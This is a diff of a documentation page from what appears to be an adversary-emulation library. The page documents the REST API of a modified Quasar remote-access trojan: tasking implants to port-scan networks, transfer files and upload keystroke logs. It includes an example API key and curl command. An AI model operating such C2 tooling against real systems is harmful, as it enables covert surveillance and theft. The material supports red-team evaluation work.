-<p>For port scan tasks (<code v-pre>task_type</code> of <code v-pre>5</code>), include the following fields in the POST JSON dictionary:</p>
+<h3 id="port-scan-tasks">Port Scan Tasks</h3>
+<p>For port scan tasks (<code translate="no" v-pre>task_type</code> of <code translate="no" v-pre>5</code>), include the following fields in the POST JSON dictionary:</p>
 <ul>
-<li><code v-pre>range</code>: string containing a valid CIDR range (e.g. <code v-pre>10.1.2.0/24</code>) to scan</li>
-<li><code v-pre>ports</code>: int array containing the ports to scan the target <code v-pre>range</code> for</li>
+<li><code translate="no" v-pre>range</code>: string containing a valid CIDR range (e.g. <code translate="no" v-pre>10.1.2.0/24</code>) to scan</li>
+<li><code translate="no" v-pre>ports</code>: int array containing the ports to scan the target <code translate="no" v-pre>range</code> for</li>
 </ul>
-<p>For <code v-pre>GET /api/tasks/{task_id}</code> requests pertaining to a process creation task, the response dictionary will contain the following fields in addition to the base response fields and the fields/values from the request dictionary:</p>
+<p>For <code translate="no" v-pre>GET /api/tasks/{task_id}</code> requests pertaining to a process creation task, the response dictionary will contain the following fields in addition to the base response fields and the fields/values from the request dictionary:</p>
 <ul>
-<li><code v-pre>range</code>: CIDR string for the scanned network</li>
-<li><code v-pre>ports</code>: int array containing the scanned ports</li>
-<li><code v-pre>result</code>: dictionary mapping IP address string to int array of open ports based on the provided target <code v-pre>ports</code> to scan.</li>
+<li><code translate="no" v-pre>range</code>: CIDR string for the scanned network</li>
+<li><code translate="no" v-pre>ports</code>: int array containing the scanned ports</li>
+<li><code translate="no" v-pre>result</code>: dictionary mapping IP address string to int array of open ports based on the provided target <code translate="no" v-pre>ports</code> to scan.</li>
 </ul>
 <p>Examples:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="port-scan-tasks-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">## Task port scan
 # POST /api/tasks
 # POST data: '{&quot;client_id&quot;: &quot;5CEF61CF22ACA6F40918643E3AAA0772&quot;, &quot;task_type&quot;: 5, &quot;range&quot;: &quot;10.0.2.9/28&quot;, &quot;ports&quot;: [8888,3389]}'
@@ -720,43 +623,38 @@ The response dictionary format varies depending on the type of task, but they wi
     }
 }</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="file-downloads-and-uploads">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#file-downloads-and-uploads">#</doc-anchor-trigger>
-        <span>File Downloads and Uploads</span>
-    </h3>
-</doc-anchor-target>
-<p><code v-pre>GET /api/transfers</code> - fetch a JSON list of all file transfers throughout the Quasar server session. The return format for a Quasar file transfer
+<h3 id="file-downloads-and-uploads">File Downloads and Uploads</h3>
+<p><code translate="no" v-pre>GET /api/transfers</code> - fetch a JSON list of all file transfers throughout the Quasar server session. The return format for a Quasar file transfer
 dictionary is as follows:</p>
 <ul>
-<li><code v-pre>id</code>: the transfer&#x27;s unique ID</li>
-<li><code v-pre>type</code>: transfer type. <code v-pre>0</code> for server-to-client, <code v-pre>1</code> for client-to-server</li>
-<li><code v-pre>size</code>: size, in bytes, of file transferred.</li>
-<li><code v-pre>transferred_size</code>: number of bytes transferred so far</li>
-<li><code v-pre>local_path</code>: file source path</li>
-<li><code v-pre>remote_path</code>: file destination path</li>
-<li><code v-pre>status_msg</code>: Status message for the file transfer (e.g. <code v-pre>Completed</code>)</li>
-<li><code v-pre>status</code>: integer status code for the file transfer:
+<li><code translate="no" v-pre>id</code>: the transfer&#x27;s unique ID</li>
+<li><code translate="no" v-pre>type</code>: transfer type. <code translate="no" v-pre>0</code> for server-to-client, <code translate="no" v-pre>1</code> for client-to-server</li>
+<li><code translate="no" v-pre>size</code>: size, in bytes, of file transferred.</li>
+<li><code translate="no" v-pre>transferred_size</code>: number of bytes transferred so far</li>
+<li><code translate="no" v-pre>local_path</code>: file source path</li>
+<li><code translate="no" v-pre>remote_path</code>: file destination path</li>
+<li><code translate="no" v-pre>status_msg</code>: Status message for the file transfer (e.g. <code translate="no" v-pre>Completed</code>)</li>
+<li><code translate="no" v-pre>status</code>: integer status code for the file transfer:
 <ul>
-<li><code v-pre>0</code>: completed successfully</li>
-<li><code v-pre>1</code>: ran into an error</li>
-<li><code v-pre>2</code>: pending</li>
-<li><code v-pre>3</code>: canceled</li>
+<li><code translate="no" v-pre>0</code>: completed successfully</li>
+<li><code translate="no" v-pre>1</code>: ran into an error</li>
+<li><code translate="no" v-pre>2</code>: pending</li>
+<li><code translate="no" v-pre>3</code>: canceled</li>
 </ul>
 </li>
 </ul>
-<p><code v-pre>GET /api/transfers/{transfer_id}</code> - fetch a JSON dictionary containing information for the Quasar file transfer pertaining to the given <code v-pre>transfer_id</code></p>
-<p><code v-pre>POST /api/transfers</code> - create a file transfer task by POSTing a JSON dictionary with the following fields:</p>
+<p><code translate="no" v-pre>GET /api/transfers/{transfer_id}</code> - fetch a JSON dictionary containing information for the Quasar file transfer pertaining to the given <code translate="no" v-pre>transfer_id</code></p>
+<p><code translate="no" v-pre>POST /api/transfers</code> - create a file transfer task by POSTing a JSON dictionary with the following fields:</p>
 <ul>
-<li><code v-pre>client_id</code>: string containing the ID of the Quasar implant to task</li>
-<li><code v-pre>type</code>: int representing the transfer type. 0 for server-to-client, 1 for client-to-server</li>
-<li><code v-pre>source</code>: string representing the path of the source file to transfer. If performing a server-to-client transfer, this path must be a valid path on the Quasar server. If performing a client-to-server transfer, this path must exist on the target machine where the implant is running.</li>
-<li><code v-pre>dest</code>: string representing the filepath or filename to save the file as. If performing a server-to-client transfer, the file will be saved using the specified filepath on the target machine where the implant is running. If performing a client-to-server transfer, the file will be saved using the specified filename in the <code v-pre>uploads</code> subdirectory of the Quasar server&#x27;s current working directory. Optional for client-to-server transfers - if not provided, it will take the filename based on the <code v-pre>source</code> filepath.</li>
+<li><code translate="no" v-pre>client_id</code>: string containing the ID of the Quasar implant to task</li>
+<li><code translate="no" v-pre>type</code>: int representing the transfer type. 0 for server-to-client, 1 for client-to-server</li>
+<li><code translate="no" v-pre>source</code>: string representing the path of the source file to transfer. If performing a server-to-client transfer, this path must be a valid path on the Quasar server. If performing a client-to-server transfer, this path must exist on the target machine where the implant is running.</li>
+<li><code translate="no" v-pre>dest</code>: string representing the filepath or filename to save the file as. If performing a server-to-client transfer, the file will be saved using the specified filepath on the target machine where the implant is running. If performing a client-to-server transfer, the file will be saved using the specified filename in the <code translate="no" v-pre>uploads</code> subdirectory of the Quasar server&#x27;s current working directory. Optional for client-to-server transfers - if not provided, it will take the filename based on the <code translate="no" v-pre>source</code> filepath.</li>
 </ul>
-<p><code v-pre>GET /api/uploadedfiles</code> - fetch a JSON dictionary mapping file upload transfer IDs to the saved file path on the Quasar server</p>
-<p><code v-pre>GET /api/uploadedfiles/{transfer_id}</code> - request the uploaded file pertaining to the given <code v-pre>transfer_id</code></p>
+<p><code translate="no" v-pre>GET /api/uploadedfiles</code> - fetch a JSON dictionary mapping file upload transfer IDs to the saved file path on the Quasar server</p>
+<p><code translate="no" v-pre>GET /api/uploadedfiles/{transfer_id}</code> - request the uploaded file pertaining to the given <code translate="no" v-pre>transfer_id</code></p>
 <p>Examples:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="file-downloads-and-uploads-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none"># GET /api/transfers
 [
     {
@@ -817,39 +715,34 @@ dictionary is as follows:</p>
     &quot;status&quot;: 2
 }</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="keystroke-log-uploads">
-    <h4>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#keystroke-log-uploads">#</doc-anchor-trigger>
-        <span>Keystroke Log Uploads</span>
-    </h4>
-</doc-anchor-target>
-<p>While <code v-pre>/api/transfers</code> is for generic file uploads and downloads, you can use the <code v-pre>/api/transfers/keylogger</code> endpoint to manage keystroke log uploads, which is a special type of file upload task for QuasarRat.
+<h4 id="keystroke-log-uploads">Keystroke Log Uploads</h4>
+<p>While <code translate="no" v-pre>/api/transfers</code> is for generic file uploads and downloads, you can use the <code translate="no" v-pre>/api/transfers/keylogger</code> endpoint to manage keystroke log uploads, which is a special type of file upload task for QuasarRat.
 The Quasar server will task the Quasar client to enumerate all files within its keystroke log directory, and the Quasar server will then generate individual file transfer tasks for each of those keystroke log files.
-Keystroke log files are uploaded to the <code v-pre>uploads/logged_keystrokes/{client_id}</code> subdirectory of the Quasar server&#x27;s current working directory, where <code v-pre>client_id</code> is the ID string of the client that uploaded the files.
-For instance, keystroke log uploads for client <code v-pre>5CEF61CF22ACA6F40918643E3AAA0772</code> will go to <code v-pre>uploads\logged_keystrokes\5CEF61CF22ACA6F40918643E3AAA0772</code>.</p>
-<p><code v-pre>POST /api/transfers/keylogger</code> - create a file transfer task by POSTing a JSON dictionary with the following fields:</p>
+Keystroke log files are uploaded to the <code translate="no" v-pre>uploads/logged_keystrokes/{client_id}</code> subdirectory of the Quasar server&#x27;s current working directory, where <code translate="no" v-pre>client_id</code> is the ID string of the client that uploaded the files.
+For instance, keystroke log uploads for client <code translate="no" v-pre>5CEF61CF22ACA6F40918643E3AAA0772</code> will go to <code translate="no" v-pre>uploads\logged_keystrokes\5CEF61CF22ACA6F40918643E3AAA0772</code>.</p>
+<p><code translate="no" v-pre>POST /api/transfers/keylogger</code> - create a file transfer task by POSTing a JSON dictionary with the following fields:</p>
 <ul>
-<li><code v-pre>client_id</code>: string containing the ID of the Quasar implant to task</li>
+<li><code translate="no" v-pre>client_id</code>: string containing the ID of the Quasar implant to task</li>
 </ul>
-<p><code v-pre>GET /api/transfers/keylogger/{task_id}</code> - returns a JSON dictionary containing information on the keystroke log upload task with ID <code v-pre>task_id</code>. The dictionary will contain the following fields:</p>
+<p><code translate="no" v-pre>GET /api/transfers/keylogger/{task_id}</code> - returns a JSON dictionary containing information on the keystroke log upload task with ID <code translate="no" v-pre>task_id</code>. The dictionary will contain the following fields:</p>
 <ul>
-<li><code v-pre>task_id</code>: Task ID string</li>
-<li><code v-pre>status</code>: integer status code for the upload task:
+<li><code translate="no" v-pre>task_id</code>: Task ID string</li>
+<li><code translate="no" v-pre>status</code>: integer status code for the upload task:
 <ul>
-<li><code v-pre>0</code>: completed successfully</li>
-<li><code v-pre>1</code>: ran into an error</li>
-<li><code v-pre>2</code>: pending</li>
-<li><code v-pre>3</code>: canceled</li>
-<li><code v-pre>4</code>: partial success (some logs failed to upload)</li>
-<li><code v-pre>5</code>: pending incomplete (unable to generate file transfers for some log files, other log files still in progress)</li>
+<li><code translate="no" v-pre>0</code>: completed successfully</li>
+<li><code translate="no" v-pre>1</code>: ran into an error</li>
+<li><code translate="no" v-pre>2</code>: pending</li>
+<li><code translate="no" v-pre>3</code>: canceled</li>
+<li><code translate="no" v-pre>4</code>: partial success (some logs failed to upload)</li>
+<li><code translate="no" v-pre>5</code>: pending incomplete (unable to generate file transfers for some log files, other log files still in progress)</li>
 </ul>
 </li>
-<li><code v-pre>status_msg</code>: Status message for the upload task (e.g. <code v-pre>Successfully retrieved all logs</code>)</li>
-<li><code v-pre>status_err_msg</code>: Status error message providing more context on non-success error codes.</li>
-<li><code v-pre>transfer_ids</code>: list of integers representing the file transfer IDs for the keystroke log files being uploaded. These can be queried via <code v-pre>GET /api/transfers/{transfer_id}</code> for individual transfer information.</li>
+<li><code translate="no" v-pre>status_msg</code>: Status message for the upload task (e.g. <code translate="no" v-pre>Successfully retrieved all logs</code>)</li>
+<li><code translate="no" v-pre>status_err_msg</code>: Status error message providing more context on non-success error codes.</li>
+<li><code translate="no" v-pre>transfer_ids</code>: list of integers representing the file transfer IDs for the keystroke log files being uploaded. These can be queried via <code translate="no" v-pre>GET /api/transfers/{transfer_id}</code> for individual transfer information.</li>
 </ul>
 <p>Examples:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="keystroke-log-uploads-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none"># GET /api/transfers/keylogger/{task_id}
 {
     &quot;task_id&quot;: &quot;fb76942c-9f28-4c0d-ab5a-7b4b5858fdb9&quot;,
@@ -871,107 +764,132 @@ For instance, keystroke log uploads for client <code v-pre>5CEF61CF22ACA6F409186
     &quot;transfer_ids&quot;: []
 }</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="authentication">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#authentication">#</doc-anchor-trigger>
-        <span>Authentication</span>
-    </h3>
-</doc-anchor-target>
-<p>All REST API requests must have an <code v-pre>APIKEY</code> header with the following API key string value: <code v-pre>81152cc4c24d327f8fe800afbfb9777c</code>.
-Incorrect or missing API keys will result in a <code v-pre>401 Unauthorized.</code> response from the REST API server.
+<h3 id="authentication">Authentication</h3>
+<p>All REST API requests must have an <code translate="no" v-pre>APIKEY</code> header with the following API key string value: <code translate="no" v-pre>81152cc4c24d327f8fe800afbfb9777c</code>.
+Incorrect or missing API keys will result in a <code translate="no" v-pre>401 Unauthorized.</code> response from the REST API server.
 This authentication method is set to prevent other parties from sending queries to the Quasar REST API server to obtain
 information on red team activity.</p>
 <p>Example curl commands with the API key:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="authentication-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">curl -s -H &quot;APIKEY:81152cc4c24d327f8fe800afbfb9777c&quot; http://10.0.2.9:8888/api/beacons</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="build-1">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#build-1">#</doc-anchor-trigger>
-        <span>Build</span>
-    </h2>
-</doc-anchor-target>
+<h2 id="build-1">Build</h2>
 <p>Built using Msbuild and .NET 4.7.2 (use release configuration for static builds):</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="build-1-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">MSBuild.exe Quasar.sln /t:Restore /p:Configuration=Release
 MSBuild.exe Quasar.sln /t:Build /p:Configuration=Release</code></pre>
 </doc-codeblock></div>
-
-                                
-                                <!-- Required only on API pages -->
-                                <doc-toolbar-member-filter-no-results></doc-toolbar-member-filter-no-results>
-                            </div>
-                            <footer id="retype-content-footer" class="clear-both">
-                            
-                                <nav id="retype-nextprev" class="print:hidden flex mt-14">
-                                    <div class="w-1/2">
-                                        <a class="px-5 py-4 h-full flex items-center break-normal font-medium text-body-link border border-base-border hover:border-base-border-hover rounded-l-lg transition-colors duration-150 relative hover:z-5" href="../../../../managedservices/menupass/resources/setup/">
-                                            <svg xmlns="http://www.w3.org/2000/svg" class="mr-3" width="24" height="24" viewBox="0 0 24 24" fill="currentColor" overflow="visible"><path d="M19 11H7.41l5.29-5.29a.996.996 0 10-1.41-1.41l-7 7a1 1 0 000 1.42l7 7a1.024 1.024 0 001.42-.01.996.996 0 000-1.41L7.41 13H19c.55 0 1-.45 1-1s-.45-1-1-1z" /><path fill="none" d="M0 0h24v24H0z" /></svg>
-                                            <span>
-                                                <span class="block text-xs font-normal text-base-text-muted">Previous</span>
-                                                <span class="block mt-1">Infrastructure - menu​Pass Setup Procedure</span>
-                                            </span>
-                                        </a>
-                                    </div>
-                            
-                                    <div class="w-1/2">
-                                        <a class="px-5 py-4 -mx-px h-full flex items-center justify-end break-normal font-medium text-body-link border border-base-border hover:border-base-border-hover rounded-r-lg transition-colors duration-150 relative hover:z-5" href="../../../../managedservices/menupass/resources/sigloader/">
-                                            <span>
-                                                <span class="block text-xs font-normal text-right text-base-text-muted">Next</span>
-                                                <span class="block mt-1">Sig​Loader Capability</span>
-                                            </span>
-                                            <svg xmlns="http://www.w3.org/2000/svg" class="ml-3" width="24" height="24" viewBox="0 0 24 24" fill="currentColor" overflow="visible"><path d="M19.92 12.38a1 1 0 00-.22-1.09l-7-7a.996.996 0 10-1.41 1.41l5.3 5.3H5c-.55 0-1 .45-1 1s.45 1 1 1h11.59l-5.29 5.29a.996.996 0 000 1.41c.19.2.44.3.7.3s.51-.1.71-.29l7-7c.09-.09.16-.21.21-.33z" /><path fill="none" d="M0 0h24v24H0z" /></svg>
-                                        </a>
-                                    </div>
-                                </nav>
-                            </footer>
-                        </main>
-                
-                        <div id="retype-page-footer" class="print:border-none border-t border-base-border pt-6 mb-8">
-                            <footer class="flex flex-wrap items-center justify-between print:justify-center">
-                                <div id="retype-footer-links" class="print:hidden">
-                                    <ul class="flex flex-wrap items-center text-sm">
-                                        <li>
-                                            <a class="inline-flex items-center mr-4 py-2 text-sm whitespace-nowrap transition-colors duration-200 ease-linear text-footer-link hover:text-footer-link-hover md:mb-0" href="https://github.com/attackevals/ael">
-                                                <svg xmlns="http://www.w3.org/2000/svg" class="mb-px mr-1" width="18" height="18" viewBox="0 0 24 24" role="presentation">
-                                                    <g fill="currentColor">
-                                                        <path d="M12 1C5.923 1 1 5.923 1 12c0 4.867 3.149 8.979 7.521 10.436.55.096.756-.233.756-.522 0-.262-.013-1.128-.013-2.049-2.764.509-3.479-.674-3.699-1.292-.124-.317-.66-1.293-1.127-1.554-.385-.207-.936-.715-.014-.729.866-.014 1.485.797 1.691 1.128.99 1.663 2.571 1.196 3.204.907.096-.715.385-1.196.701-1.471-2.448-.275-5.005-1.224-5.005-5.432 0-1.196.426-2.186 1.128-2.956-.111-.275-.496-1.402.11-2.915 0 0 .921-.288 3.024 1.128a10.193 10.193 0 0 1 2.75-.371c.936 0 1.871.123 2.75.371 2.104-1.43 3.025-1.128 3.025-1.128.605 1.513.221 2.64.111 2.915.701.77 1.127 1.747 1.127 2.956 0 4.222-2.571 5.157-5.019 5.432.399.344.743 1.004.743 2.035 0 1.471-.014 2.654-.014 3.025 0 .289.206.632.756.522C19.851 20.979 23 16.854 23 12c0-6.077-4.922-11-11-11Z"/>
-                                                    </g>
-                                                </svg>
-                                                <span>ATTACK Evaluations Library GitHub</span>
-                                            </a>
-                                        </li>
-                                    </ul>
-                                </div>
-                                <div id="retype-copyright" class="print:justify-center py-2 text-footer-text font-footer-link-weight text-sm leading-relaxed"><p>© Copyright 2026. All rights reserved.</p></div>
-                            </footer>
-                        </div>
-                    </div>
-                
-                    <!-- Rendered if sidebar right is enabled -->
-                    <!-- Sidebar right skeleton-->
-                    <div v-cloak class="fixed top-0 bottom-0 right-0 translate-x-full bg-sidebar-right-bg border-sidebar-right-border lg:sticky lg:border-l lg:shrink-0 lg:pt-6 lg:transform-none sm:w-1/2 lg:w-64 lg:z-0 md:w-104 sidebar-right skeleton">
-                        <div class="pl-5">
-                            <div class="w-32 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
-                            <div class="w-48 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
-                            <div class="w-40 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
-                        </div>
-                    </div>
-                
-                    <!-- User should be able to hide sidebar right -->
-                    <doc-sidebar-right v-cloak></doc-sidebar-right>
-                </div>
-
+<div id="retype-backlinks">
+    <h2>See also</h2>
+<div class="card-compact-group">
+<div class="card-compact-container">
+    <a href="/ael/managedservices/menupass/resources/fyanti/" class="group card-compact no-link">
+        <div class="card-compact-body">
+            <div class="card-compact-header">
+                <span class="card-compact-title">FYAnt</span>
             </div>
+            <p class="card-compact-description">FYAnti Diagram</p>
         </div>
-    
-        <doc-search-mobile></doc-search-mobile>
-        <doc-back-to-top></doc-back-to-top>
+    </a>
+</div>
+<div class="card-compact-container">
+    <a href="/ael/managedservices/menupass/" class="group card-compact no-link">
+        <div class="card-compact-body">
+            <div class="card-compact-header">
+                <span class="card-compact-title">menuPass</span>
+            </div>
+            <p class="card-compact-description">License</p>
+        </div>
+    </a>
+</div>
+<div class="card-compact-container">
+    <a href="/ael/managedservices/menupass/resources/" class="group card-compact no-link">
+        <div class="card-compact-body">
+            <div class="card-compact-header">
+                <span class="card-compact-title">Resources</span>
+            </div>
+            <p class="card-compact-description">The Resources directory contains the following:</p>
+        </div>
+    </a>
+</div>
+</div>
+</div>
+
+                
+                <!-- Required only on API pages -->
+                <doc-toolbar-member-filter-no-results></doc-toolbar-member-filter-no-results>
+            </div>
+            <footer id="retype-content-footer" class="clear-both">
+            
+                <nav id="retype-nextprev" class="print:hidden flex mt-14">
+                    <div class="w-1/2">
+                        <a class="px-5 py-4 h-full flex items-center break-normal font-medium text-body-link border border-base-border hover:border-base-border-hover rounded-l-lg transition-colors duration-150 relative hover:z-5" href="../../../../managedservices/menupass/resources/setup/">
+                            <svg xmlns="http://www.w3.org/2000/svg" class="mr-3" width="24" height="24" viewBox="0 0 24 24" fill="currentColor" overflow="visible"><path d="M19 11H7.41l5.29-5.29a.996.996 0 10-1.41-1.41l-7 7a1 1 0 000 1.42l7 7a1.024 1.024 0 001.42-.01.996.996 0 000-1.41L7.41 13H19c.55 0 1-.45 1-1s-.45-1-1-1z" /><path fill="none" d="M0 0h24v24H0z" /></svg>
+                            <span>
+                                <span class="block text-xs font-normal text-base-text-muted">Previous</span>
+                                <span class="block mt-1">Infrastructure - menu​Pass Setup Procedure</span>
+                            </span>
+                        </a>
+                    </div>
+            
+                    <div class="w-1/2">
+                        <a class="px-5 py-4 -mx-px h-full flex items-center justify-end break-normal font-medium text-body-link border border-base-border hover:border-base-border-hover rounded-r-lg transition-colors duration-150 relative hover:z-5" href="../../../../managedservices/menupass/resources/sigloader/">
+                            <span>
+                                <span class="block text-xs font-normal text-right text-base-text-muted">Next</span>
+                                <span class="block mt-1">Sig​Loader Capability</span>
+                            </span>
+                            <svg xmlns="http://www.w3.org/2000/svg" class="ml-3" width="24" height="24" viewBox="0 0 24 24" fill="currentColor" overflow="visible"><path d="M19.92 12.38a1 1 0 00-.22-1.09l-7-7a.996.996 0 10-1.41 1.41l5.3 5.3H5c-.55 0-1 .45-1 1s.45 1 1 1h11.59l-5.29 5.29a.996.996 0 000 1.41c.19.2.44.3.7.3s.51-.1.71-.29l7-7c.09-.09.16-.21.21-.33z" /><path fill="none" d="M0 0h24v24H0z" /></svg>
+                        </a>
+                    </div>
+                </nav>
+            </footer>
+        </main>
+
+        <div id="retype-page-footer" class="print:border-none border-t border-base-border pt-6 mb-8">
+            <footer class="flex flex-wrap items-center justify-between print:justify-center">
+                <div id="retype-footer-links" class="print:hidden">
+                    <ul class="flex flex-wrap items-center text-sm">
+                        <li>
+                            <a class="inline-flex items-center mr-4 py-2 text-sm whitespace-nowrap transition-colors duration-200 ease-linear text-footer-link hover:text-footer-link-hover md:mb-0" href="https://github.com/attackevals/ael">
+                                <svg xmlns="http://www.w3.org/2000/svg" class="block shrink-0 mr-1" width="18" height="18" viewBox="0 0 24 24" role="presentation">
+                                    <g fill="currentColor">
+                                        <path d="M10.226 17.284c-2.965-.36-5.054-2.493-5.054-5.256 0-1.123.404-2.336 1.078-3.144-.292-.741-.247-2.314.09-2.965.898-.112 2.111.36 2.83 1.01.853-.269 1.752-.404 2.853-.404 1.1 0 1.999.135 2.807.382.696-.629 1.932-1.1 2.83-.988.315.606.36 2.179.067 2.942.72.854 1.101 2 1.101 3.167 0 2.763-2.089 4.852-5.098 5.234.763.494 1.28 1.572 1.28 2.807v2.336c0 .674.561 1.056 1.235.786 4.066-1.55 7.255-5.615 7.255-10.646C23.5 6.188 18.334 1 11.978 1 5.62 1 .5 6.188.5 12.545c0 4.986 3.167 9.12 7.435 10.669.606.225 1.19-.18 1.19-.786V20.63a2.9 2.9 0 0 1-1.078.224c-1.483 0-2.359-.808-2.987-2.313-.247-.607-.517-.966-1.034-1.033-.27-.023-.359-.135-.359-.27 0-.27.45-.471.898-.471.652 0 1.213.404 1.797 1.235.45.651.921.943 1.483.943.561 0 .92-.202 1.437-.719.382-.381.674-.718.944-.943"/>
+                                    </g>
+                                </svg>
+                                <span>ATTACK Evaluations Library GitHub</span>
+                            </a>
+                        </li>
+                    </ul>
+                </div>
+                <div id="retype-copyright" class="print:justify-center py-2 text-footer-text font-footer-link text-sm leading-relaxed"><p>© Copyright 2026. All rights reserved.</p></div>
+            </footer>
+        </div>
     </div>
+
+    <!-- Rendered if sidebar right is enabled -->
+    <!-- Sidebar right skeleton-->
+    <div v-cloak class="fixed top-0 bottom-0 right-0 translate-x-full bg-sidebar-right-bg border-sidebar-right-border lg:sticky lg:border-l lg:shrink-0 lg:pt-6 lg:translate-x-0 sm:w-1/2 lg:w-64 lg:z-0 md:w-104 sidebar-right skeleton">
+        <div class="pl-5">
+            <div class="w-32 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+            <div class="w-48 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+            <div class="w-40 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+        </div>
+    </div>
+
+    <!-- User should be able to hide sidebar right -->
+    <doc-sidebar-right v-cloak></doc-sidebar-right>
+</div>
+
+        </div>
+    </div>
+
+    <doc-search-mobile></doc-search-mobile>
+    <doc-back-to-top></doc-back-to-top>
+</div>
 
 
     <div id="retype-overlay-target"></div>
 
-    <script data-cfasync="false">window.__DOCS__ = { "title": "Quasar (Modified)", level: 4, icon: "file", hasPrism: true, hasMermaid: false, hasMath: false, tocDepth: 23 }</script>
+        <script data-cfasync="false">window.__DOCS__ = { "title": "Quasar (Modified)", level: 4, icon: "file", hasPrism: true, hasInstagram: false, hasMermaid: false, hasMath: false, tocDepth: 23, "md": "/managedservices/menupass/resources/quasar/readme.md" }</script>
 </body>
 </html>
